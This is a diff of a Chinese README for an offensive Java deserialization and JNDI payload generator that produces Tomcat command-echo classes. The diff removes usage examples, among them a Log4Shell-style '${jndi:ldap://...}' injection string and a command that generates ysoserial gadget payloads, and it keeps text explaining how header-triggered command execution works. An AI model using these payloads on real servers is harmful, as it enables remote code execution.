@@ -18,22 +18,11 @@
 在回显类前面加大写C即是构造方法实现，反之则在静态代码块中。
 
 加这个的原因是重名类静态代码加载只会执行一次，如果你需要打入一次重复使用就加大写的C。
-例如 `EX-CTomcatEcho`
+例如 `EX-CTomcatEcho`。
 
 # 使用说明
 
-这个功能同时支持 JNDI Injection与恶意类的生成
-
-+ JNDIExploit
-```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
-```
-
-+ ysoserial
-```
-java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
-```
-
+这个功能同时支持 JNDI Injection与恶意类的生成。
 
 对于 Echo 类的回显，是基于在线程组中找到带有指定 Header 头部的请求、执行命令并回显的利用方式。
 
